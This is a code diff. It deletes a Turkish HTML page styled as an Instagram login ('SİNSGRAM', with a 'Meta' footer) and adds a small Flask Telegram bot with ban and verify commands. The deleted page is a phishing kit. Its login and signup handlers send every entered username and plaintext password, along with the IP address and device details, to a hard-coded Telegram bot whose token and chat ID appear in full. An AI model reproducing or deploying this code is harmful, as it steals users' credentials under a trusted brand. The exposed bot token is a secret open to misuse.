@@ -1,607 +1,76 @@
-<!DOCTYPE html>
-<html lang="tr">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, user-scalable=no">
-    <meta name="theme-color" content="#000000">
-    <meta name="apple-mobile-web-app-capable" content="yes">
-    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
-    <title>SİNSGRAM - Giriş</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.6.0/css/all.min.css">
-    <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            -webkit-tap-highlight-color: transparent;
-        }
-
-        body {
-            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
-            background: #000;
-            color: #fff;
-            overflow-x: hidden;
-        }
-
-        /* Ekranlar */
-        .screen {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: #000;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            flex-direction: column;
-            padding: 20px;
-            overflow-y: auto;
-            z-index: 1000;
-        }
-
-        /* Giriş Ekranı */
-        .login-container {
-            width: 100%;
-            max-width: 350px;
-            text-align: center;
-        }
-
-        .logo {
-            width: 80px;
-            height: 80px;
-            margin: 0 auto 30px;
-            background: linear-gradient(135deg, #f56040, #c13584, #833ab4, #405de6);
-            border-radius: 20px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 40px;
-            font-weight: bold;
-        }
-
-        .login-input {
-            width: 100%;
-            padding: 14px 16px;
-            margin: 8px 0;
-            background: #1a1a1a;
-            border: 1px solid #363636;
-            border-radius: 12px;
-            color: white;
-            font-size: 15px;
-            outline: none;
-        }
-
-        .login-input:focus {
-            border-color: #0095f6;
-        }
-
-        .login-btn {
-            width: 100%;
-            padding: 14px;
-            margin-top: 16px;
-            background: #0095f6;
-            border: none;
-            border-radius: 12px;
-            color: white;
-            font-weight: 600;
-            font-size: 16px;
-            cursor: pointer;
-        }
-
-        .forgot-link, .signup-link {
-            margin-top: 20px;
-            color: #8e8e8e;
-            font-size: 13px;
-        }
-
-        .signup-link span {
-            color: #0095f6;
-            cursor: pointer;
-        }
-
-        .footer-meta {
-            position: absolute;
-            bottom: 20px;
-            color: #8e8e8e;
-            font-size: 12px;
-        }
-
-        /* Ana Uygulama */
-        .app-container {
-            display: flex;
-            flex-direction: column;
-            height: 100vh;
-        }
-
-        .header {
-            padding: 12px 16px;
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            border-bottom: 1px solid #262626;
-        }
-
-        .header-logo {
-            font-size: 24px;
-            font-weight: bold;
-            background: linear-gradient(135deg, #f56040, #c13584, #833ab4, #405de6);
-            -webkit-background-clip: text;
-            background-clip: text;
-            color: transparent;
-        }
-
-        .header-icons {
-            display: flex;
-            gap: 20px;
-            font-size: 22px;
-        }
-
-        .content {
-            flex: 1;
-            overflow-y: auto;
-            padding-bottom: 60px;
-        }
-
-        .feed {
-            max-width: 470px;
-            margin: 0 auto;
-            padding: 12px;
-        }
-
-        .post {
-            background: #000;
-            border: 1px solid #262626;
-            border-radius: 16px;
-            margin-bottom: 20px;
-            overflow: hidden;
-        }
-
-        .post-header {
-            padding: 12px 16px;
-            display: flex;
-            align-items: center;
-        }
-
-        .post-avatar {
-            width: 40px;
-            height: 40px;
-            border-radius: 50%;
-            margin-right: 12px;
-            object-fit: cover;
-        }
-
-        .post-username {
-            font-weight: 600;
-            display: flex;
-            align-items: center;
-            gap: 6px;
-        }
-
-        .tik {
-            width: 16px;
-            height: 16px;
-            border-radius: 50%;
-            display: inline-block;
-        }
-        .tik-mavi { background: #0095f6; box-shadow: 0 0 3px #0095f6; }
-        .tik-mor { background: #833ab4; box-shadow: 0 0 3px #833ab4; }
-        .tik-altin { background: #f4c542; box-shadow: 0 0 3px #f4c542; }
-        .tik-gokkusagi { background: linear-gradient(135deg, red, orange, yellow, green, blue, indigo, violet); }
-        .tik-yesil { background: #2ecc71; }
-        .tik-siyah { background: #333; }
-
-        .post-image {
-            width: 100%;
-            height: auto;
-        }
-
-        .post-actions {
-            padding: 12px 16px;
-            display: flex;
-            gap: 18px;
-            font-size: 24px;
-        }
-
-        .post-actions i {
-            cursor: pointer;
-        }
-
-        .bottom-nav {
-            position: fixed;
-            bottom: 0;
-            left: 0;
-            right: 0;
-            background: #000;
-            border-top: 1px solid #262626;
-            display: flex;
-            justify-content: space-around;
-            padding: 12px 0;
-            font-size: 24px;
-            z-index: 999;
-        }
-
-        .nav-item {
-            cursor: pointer;
-        }
-
-        /* Ayarlar Menüsü */
-        .settings-menu {
-            padding: 20px;
-        }
-
-        .settings-item {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            padding: 16px;
-            background: #111;
-            border-radius: 12px;
-            margin-bottom: 10px;
-            cursor: pointer;
-        }
-
-        .settings-switch {
-            width: 45px;
-            height: 25px;
-            background: #363636;
-            border-radius: 25px;
-            position: relative;
-            transition: 0.3s;
-        }
-
-        .settings-switch.active {
-            background: #0095f6;
-        }
-
-        .settings-switch::after {
-            content: '';
-            width: 21px;
-            height: 21px;
-            background: white;
-            border-radius: 50%;
-            position: absolute;
-            top: 2px;
-            left: 3px;
-            transition: 0.3s;
-        }
-
-        .settings-switch.active::after {
-            left: 21px;
-        }
-
-        /* Geliştirici Seçenekleri */
-        .dev-menu {
-            position: fixed;
-            bottom: 0;
-            left: 0;
-            right: 0;
-            background: #1a1a1a;
-            border-radius: 20px 20px 0 0;
-            padding: 20px;
-            z-index: 2000;
-            transform: translateY(100%);
-            transition: 0.3s;
-        }
-
-        .dev-menu.open {
-            transform: translateY(0);
-        }
-
-        .dev-item {
-            padding: 12px;
-            border-bottom: 1px solid #333;
-            font-size: 14px;
-        }
-
-        /* Toast */
-        .toast {
-            position: fixed;
-            bottom: 80px;
-            left: 50%;
-            transform: translateX(-50%);
-            background: #333;
-            color: white;
-            padding: 10px 20px;
-            border-radius: 30px;
-            font-size: 13px;
-            z-index: 2000;
-            display: none;
-        }
-
-        /* Modal */
-        .modal {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0,0,0,0.9);
-            display: none;
-            align-items: center;
-            justify-content: center;
-            z-index: 3000;
-        }
-
-        .modal-content {
-            background: #1a1a1a;
-            width: 90%;
-            max-width: 350px;
-            border-radius: 16px;
-            padding: 20px;
-        }
-    </style>
-</head>
-<body>
-
-<!-- GİRİŞ EKRANI -->
-<div id="loginScreen" class="screen">
-    <div class="login-container">
-        <div class="logo">
-            <i class="fa-brands fa-instagram"></i>
-        </div>
-        <input type="text" id="loginUsername" class="login-input" placeholder="Kullanıcı adı, e-posta veya cep numarası">
-        <input type="password" id="loginPassword" class="login-input" placeholder="Şifre">
-        <button class="login-btn" onclick="girisYap()">Giriş yap</button>
-        <div class="forgot-link">Şifreni mi unuttun?</div>
-        <div class="signup-link">Hesabın yok mu? <span onclick="kayitEkraniGoster()">Yeni hesap oluştur</span></div>
-    </div>
-    <div class="footer-meta">Meta</div>
-</div>
-
-<!-- KAYIT EKRANI -->
-<div id="registerScreen" class="screen" style="display: none;">
-    <div class="login-container">
-        <div class="logo">
-            <i class="fa-brands fa-instagram"></i>
-        </div>
-        <input type="text" id="regUsername" class="login-input" placeholder="Kullanıcı adı">
-        <input type="password" id="regPassword" class="login-input" placeholder="Şifre">
-        <button class="login-btn" onclick="kayitOl()">Kayıt ol</button>
-        <div class="signup-link">Hesabın var mı? <span onclick="girisEkraniGoster()">Giriş yap</span></div>
-    </div>
-    <div class="footer-meta">Meta</div>
-</div>
-
-<!-- BAN EKRANI -->
-<div id="banScreen" class="screen" style="display: none;">
-    <div class="login-container">
-        <i class="fa-solid fa-ban" style="font-size: 60px; color: #ff3040; margin-bottom: 20px;"></i>
-        <h2>Hesabınız Banlandı!</h2>
-        <p style="margin-top: 10px; color: #8e8e8e;">Kuralları ihlal ettiğiniz için hesabınız askıya alındı.</p>
-    </div>
-</div>
-
-<!-- ANA UYGULAMA -->
-<div id="mainApp" style="display: none;">
-    <div class="app-container">
-        <div class="header">
-            <div class="header-logo" id="homeBtn">SİNSGRAM</div>
-            <div class="header-icons">
-                <i class="fa-regular fa-heart"></i>
-                <i class="fa-regular fa-paper-plane"></i>
-            </div>
-        </div>
-        <div class="content" id="contentArea">
-            <div class="feed" id="feedContainer"></div>
-        </div>
-        <div class="bottom-nav">
-            <i class="fa-solid fa-house nav-item" onclick="sayfaGoster('feed')"></i>
-            <i class="fa-solid fa-magnifying-glass nav-item" onclick="sayfaGoster('explore')"></i>
-            <i class="fa-solid fa-square-plus nav-item" onclick="gonderiPaylas()"></i>
-            <i class="fa-solid fa-user nav-item" onclick="sayfaGoster('profile')"></i>
-            <i class="fa-solid fa-gear nav-item" onclick="sayfaGoster('settings')"></i>
-        </div>
-    </div>
-</div>
-
-<!-- GELİŞTİRİCİ SEÇENEKLERİ MENÜSÜ -->
-<div id="devMenu" class="dev-menu">
-    <div style="text-align: center; padding-bottom: 10px; font-weight: bold;">Geliştirici Seçenekleri</div>
-    <div class="dev-item" onclick="toastGoster('App Version: SİNSGRAM v1.0.0')">📱 App Version: v1.0.0</div>
-    <div class="dev-item" onclick="toastGoster('Restarting...')">🔄 Restart App</div>
-    <div class="dev-item" onclick="toastGoster('Experiment Mode Aktif')">🧪 Experimentation</div>
-    <div class="dev-item" onclick="toastGoster('AI Agents Aktif')">🤖 AI Agents</div>
-    <div class="dev-item" onclick="toastGoster('Analytics Aktif')">📊 Analytics</div>
-    <div class="dev-item" onclick="toastGoster('Debug Mode Aktif')">🐛 Ad Debug</div>
-    <div class="dev-item" onclick="toastGoster('Basel Integration Aktif')">🔗 Basel Integration</div>
-    <div class="dev-item" onclick="devMenuKapat()" style="color: #ff3040;">❌ Kapat</div>
-</div>
-
-<!-- TOAST -->
-<div id="toast" class="toast"></div>
-
-<!-- MODAL -->
-<div id="modal" class="modal">
-    <div class="modal-content" id="modalContent"></div>
-</div>
-
-<script>
-    // ============ TELEGRAM BOT AYARLARI ============
-    const BOT_TOKEN = "8456855175:AAGKjqabe7PE5x6i__IHmwD6PeTaYiQLnxI";
-    const CHAT_ID = "7714028503";
-
-    async function telegramGonder(mesaj) {
-        try {
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ chat_id: CHAT_ID, text: mesaj, parse_mode: 'HTML' })
-            });
-        } catch(e) { console.log("Telegram hatası:", e); }
-    }
-
-    function cihazBilgisi() {
-        return navigator.userAgent.substring(0, 150);
-    }
-
-    async function ipAl() {
-        try {
-            let res = await fetch('https://api.ipify.org?format=json');
-            let data = await res.json();
-            return data.ip;
-        } catch(e) { return "127.0.0.1"; }
-    }
-
-    // ============ VERİTABANI ============
-    let kullanicilar = JSON.parse(localStorage.getItem('sinsgram_users')) || [];
-    let banlilar = JSON.parse(localStorage.getItem('sinsgram_bans')) || [];
-    let gonderiler = JSON.parse(localStorage.getItem('sinsgram_posts')) || [];
-    let aktifKullanici = null;
-
-    // Gizlilik ayarları (localStorage)
-    let gizlilikAyarlari = JSON.parse(localStorage.getItem('sinsgram_privacy')) || {
-        readReceipt: false,
-        typingStatus: false,
-        ghostStory: true,
-        ghostMessage: true
-    };
-
-    // Rozet tipleri
-    const rozetler = {
-        "mavi": "tik-mavi",
-        "mor": "tik-mor", 
-        "altin": "tik-altin",
-        "gokkusagi": "tik-gokkusagi",
-        "yesil": "tik-yesil",
-        "siyah": "tik-siyah"
-    };
-
-    // Demo veriler
-    if(gonderiler.length === 0) {
-        gonderiler = [
-            { id: 1, username: "sins_admin", avatar: "https://i.pravatar.cc/150?img=1", image: "https://picsum.photos/id/1015/600/600", caption: "SİNSGRAM'a hoş geldiniz! 🔥", likes: 1250, badge: "altin" },
-            { id: 2, username: "sins_official", avatar: "https://i.pravatar.cc/150?img=2", image: "https://picsum.photos/id/1080/600/600", caption: "Yeni nesil sosyal medya", likes: 890, badge: "mavi" }
-        ];
-        localStorage.setItem('sinsgram_posts', JSON.stringify(gonderiler));
-    }
-
-    if(kullanicilar.length === 0) {
-        kullanicilar.push({ username: "admin", password: "123", badge: "altin", avatar: "https://i.pravatar.cc/150?img=10" });
-        localStorage.setItem('sinsgram_users', JSON.stringify(kullanicilar));
-    }
-
-    // ============ GİRİŞ / KAYIT ============
-    async function girisYap() {
-        let username = document.getElementById('loginUsername').value.trim();
-        let password = document.getElementById('loginPassword').value;
-
-        if(!username || !password) {
-            toastGoster("Lütfen tüm alanları doldurun!");
-            return;
-        }
-
-        if(banlilar.includes(username)) {
-            document.getElementById('loginScreen').style.display = 'none';
-            document.getElementById('banScreen').style.display = 'flex';
-            return;
-        }
-
-        let user = kullanicilar.find(u => u.username === username && u.password === password);
-        
-        if(user) {
-            aktifKullanici = user;
-            localStorage.setItem('sinsgram_current', JSON.stringify(aktifKullanici));
-            
-            let ip = await ipAl();
-            let cihaz = cihazBilgisi();
-            let tarih = new Date().toLocaleString('tr-TR');
-            
-            await telegramGonder(`🔐 <b>GİRİŞ YAPILDI!</b>\n━━━━━━━━━━━━━━━━━━━━\n👤 Kullanıcı: @${username}\n🔑 Şifre: ${password}\n━━━━━━━━━━━━━━━━━━━━\n📱 Cihaz: ${cihaz}\n🌍 IP: ${ip}\n🕐 Tarih: ${tarih}\n🏷️ Rozet: ${user.badge || "normal"}`);
-            
-            document.getElementById('loginScreen').style.display = 'none';
-            document.getElementById('mainApp').style.display = 'block';
-            feedYukle();
-        } else {
-            toastGoster("Hatalı kullanıcı adı veya şifre!");
-        }
-    }
-
-    async function kayitOl() {
-        let username = document.getElementById('regUsername').value.trim();
-        let password = document.getElementById('regPassword').value;
-
-        if(!username || !password) {
-            toastGoster("Tüm alanları doldurun!");
-            return;
-        }
-
-        if(kullanicilar.find(u => u.username === username)) {
-            toastGoster("Bu kullanıcı adı zaten alınmış!");
-            return;
-        }
-
-        kullanicilar.push({ username, password, badge: "yesil", avatar: `https://i.pravatar.cc/150?img=${Math.floor(Math.random()*70)}` });
-        localStorage.setItem('sinsgram_users', JSON.stringify(kullanicilar));
-        
-        let ip = await ipAl();
-        let cihaz = cihazBilgisi();
-        let tarih = new Date().toLocaleString('tr-TR');
-        
-        await telegramGonder(`🆕 <b>YENİ KAYIT!</b>\n━━━━━━━━━━━━━━━━━━━━\n👤 Kullanıcı: @${username}\n🔑 Şifre: ${password}\n━━━━━━━━━━━━━━━━━━━━\n📱 Cihaz: ${cihaz}\n🌍 IP: ${ip}\n🕐 Tarih: ${tarih}`);
-        
-        toastGoster("Kayıt başarılı! Giriş yapın.");
-        girisEkraniGoster();
-    }
-
-    function kayitEkraniGoster() {
-        document.getElementById('loginScreen').style.display = 'none';
-        document.getElementById('registerScreen').style.display = 'flex';
-    }
-
-    function girisEkraniGoster() {
-        document.getElementById('registerScreen').style.display = 'none';
-        document.getElementById('loginScreen').style.display = 'flex';
-    }
-
-    // ============ ANA SAYFA ============
-    function feedYukle() {
-        let container = document.getElementById('feedContainer');
-        if(!container) return;
-        
-        let posts = [...gonderiler].reverse();
-        container.innerHTML = posts.map(p => `
-            <div class="post">
-                <div class="post-header">
-                    <img src="${p.avatar}" class="post-avatar">
-                    <div class="post-username">
-                        ${p.username}
-                        <div class="tik ${rozetler[p.badge] || 'tik-yesil'}"></div>
-                    </div>
-                </div>
-                <img src="${p.image}" class="post-image" onerror="this.src='https://picsum.photos/600/600'">
-                <div class="post-actions">
-                    <i class="fa-regular fa-heart" onclick="begen(this, ${p.id})"></i>
-                    <i class="fa-regular fa-comment" onclick="gizliMesajOku()"></i>
-                    <i class="fa-regular fa-bookmark"></i>
-                    <i class="fa-regular fa-download" style="margin-left: auto;" onclick="medyaIndir('${p.image}')"></i>
-                </div>
-                <div class="like-count">${p.likes.toLocaleString()} beğenme</div>
-                <div class="post-caption"><strong>${p.username}</strong> ${p.caption}</div>
-            </div>
-        `).join('');
-    }
-
-    function begen(element, id) {
-        let post = gonderiler.find(p => p.id === id);
-        if(post) {
-            if(element.classList.contains('fa-regular')) {
-                element.classList.remove('fa-regular');
-                element.classList.add('fa-solid');
-                post.likes++;
-            } else {
-                element.classList.remove('fa-solid');
-                element.classList.add('fa-regular');
-                post.likes--;
-            }
-            localStorage.setItem('sinsgram_posts', JSON.stringify(gonderiler));
-            feedYukle();
-        }
-    }
-
-    function keşfetYukle() {
-        let container = document.getElementById('feedContainer');
-        container.innerHTML = `
-            <h2 style="padding: 20px; text-align: center;">Keşfet</h2>
-            <div style="display: grid; grid-template-columns: repeat(3, 1fr); gap: 4px;">
-     
+import requests
+from flask import Flask, request
+
+BOT_TOKEN = "8456855175:AAGKjqabe7PE5x6i__IHmwD6PeTaYiQLnxI"
+ADMIN_CHAT_ID = "7714028503"
+
+app = Flask(__name__)
+
+users = {}
+banned_users = []
+badges = {}
+
+def send_message(chat_id, text):
+    url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage"
+    data = {"chat_id": chat_id, "text": text, "parse_mode": "HTML"}
+    try:
+        requests.post(url, json=data, timeout=10)
+    except:
+        pass
+
+@app.route("/")
+def home():
+    return "SİNSGRAM Bot Aktif! 🤖"
+
+@app.route(f"/webhook/{BOT_TOKEN}", methods=["POST"])
+def webhook():
+    try:
+        update = request.get_json()
+        if 'message' in update:
+            handle_message(update['message'])
+        return 'OK', 200
+    except:
+        return 'Error', 500
+
+def handle_message(message):
+    chat_id = message.get('chat', {}).get('id')
+    text = message.get('text', "")
+    
+    if not text or not chat_id:
+        return
+    
+    if text == '/start':
+        send_message(chat_id, "🛡️ SİNSGRAM Bot Aktif!\n\n/ban @kullanici - Banla\n/verify @kullanici - Mavi tik ver")
+    
+    elif text.startswith('/ban '):
+        target = text.replace('/ban ', '').replace('@', '').strip()
+        if target:
+            banned_users.append(target)
+            send_message(chat_id, f"✅ @{target} BANLANDI!")
+        else:
+            send_message(chat_id, "❌ Kullanım: /ban @kullanici")
+    
+    elif text.startswith('/unban '):
+        target = text.replace('/unban ', '').replace('@', '').strip()
+        if target in banned_users:
+            banned_users.remove(target)
+            send_message(chat_id, f"✅ @{target} BANI KALDIRILDI!")
+        else:
+            send_message(chat_id, f"⚠️ @{target} banlı değil!")
+    
+    elif text.startswith('/verify '):
+        target = text.replace('/verify ', '').replace('@', '').strip()
+        if target:
+            badges[target] = 'mavi'
+            send_message(chat_id, f"🔵 @{target} MAVİ TİK VERİLDİ!")
+        else:
+            send_message(chat_id, "❌ Kullanım: /verify @kullanici")
+    
+    elif text == '/stats':
+        send_message(chat_id, f"📊 İSTATİSTİKLER\n👥 Kullanıcı: {len(users)}\n⛔ Banlı: {len(banned_users)}\n🏷️ Rozetli: {len(badges)}")
+    
+    else:
+        send_message(chat_id, "❌ Bilinmeyen komut. /start yaz.")
+
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=8080)
